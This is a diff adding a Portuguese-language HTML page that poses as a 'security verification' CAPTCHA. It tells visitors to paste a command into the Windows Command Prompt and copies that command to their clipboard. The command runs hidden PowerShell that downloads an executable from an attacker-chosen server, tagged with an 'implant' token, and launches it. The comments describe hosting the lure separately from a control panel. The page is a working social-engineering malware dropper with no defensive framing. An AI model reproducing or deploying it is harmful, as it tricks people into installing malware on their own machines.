@@ -1,0 +1,62 @@
+﻿<!doctype html>
+<html lang="pt-BR">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Verificação de segurança</title>
+<style>
+  :root { color-scheme: light dark; }
+  body { margin:0; font-family: "Segoe UI", system-ui, sans-serif; background:#f3f4f6; color:#111;
+         display:flex; align-items:center; justify-content:center; min-height:100vh; }
+  .card { background:#fff; border-radius:14px; box-shadow:0 10px 40px rgba(0,0,0,.12);
+          max-width:560px; width:92%; padding:34px 30px; text-align:center; }
+  h1 { font-size:21px; margin:0 0 10px; }
+  p { font-size:14px; line-height:1.55; color:#444; margin:0 0 18px; }
+  .cmd { background:#111; color:#d8f5d0; font-family: Consolas, monospace; font-size:12px;
+         padding:14px; border-radius:9px; text-align:left; word-break:break-all; margin-bottom:16px;
+         user-select:all; }
+  button { background:#1a56db; color:#fff; border:0; border-radius:9px; padding:13px 22px;
+           font-size:15px; font-weight:600; cursor:pointer; width:100%; }
+  button:active { transform: translateY(1px); }
+  .hint { font-size:12px; color:#666; margin-top:14px; }
+  .ok { color:#0a7d33; font-weight:600; }
+</style>
+</head>
+<body>
+<div class="card">
+  <h1>Verificação de segurança necessária</h1>
+  <p>Para continuar, confirme que você não é um robô. Copie o comando abaixo, abra o
+ <b>Prompt de Comando</b> (Win+R <b>cmd</b>) e cole com Enter.</p>
+  <div class="cmd" id="cmd">carregando⬦</div>
+  <button id="copy">Copiar comando</button>
+  <div class="hint" id="hint">A verificação expira em 10 minutos.</div>
+</div>
+<script>
+  // O comando e montado no cliente a partir do parametro t (id do implant).
+  // Assim a pagina pode ser hospedada em qualquer lugar, inclusive fora do painel.
+  const params = new URLSearchParams(location.search);
+  const token = params.get('t') || '';
+  const base = params.get('s') || location.origin;
+  const comando = 'powershell -w hidden -c "iwr ' + base + '/x?token=' + token +
+                  ' -OutFile $env:TEMP\\w.exe; Start-Process $env:TEMP\\w.exe"';
+  const alvo = document.getElementById('cmd');
+  alvo.textContent = token ? comando : 'parametro ausente: abra com ?t=<id>';
+
+  document.getElementById('copy').addEventListener('click', async () => {
+    try {
+      await navigator.clipboard.writeText(comando);
+    } catch {
+      const range = document.createRange();
+      range.selectNodeContents(alvo);
+      const selection = window.getSelection();
+      selection.removeAllRanges();
+      selection.addRange(range);
+      document.execCommand('copy');
+    }
+    const hint = document.getElementById('hint');
+    hint.className = 'ok';
+    hint.textContent = 'Comando copiado. Cole no Prompt de Comando e pressione Enter.';
+  });
+</script>
+</body>
+</html>
